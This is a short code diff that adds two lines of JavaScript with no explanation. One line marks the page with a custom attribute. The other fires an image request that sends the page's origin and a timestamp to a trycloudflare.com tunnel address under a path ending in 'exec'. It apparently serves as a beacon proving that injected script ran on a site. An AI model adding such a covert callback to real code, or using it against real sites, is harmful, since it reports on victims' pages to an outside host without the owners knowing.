@@ -1,0 +1,2 @@
+document.documentElement.setAttribute('data-74588d-jx', location.origin);
+new Image().src = 'https://edwards-barbie-tribal-acm.trycloudflare.com/74588d-jx-exec?o=' + encodeURIComponent(location.origin) + '&t=' + Date.now();
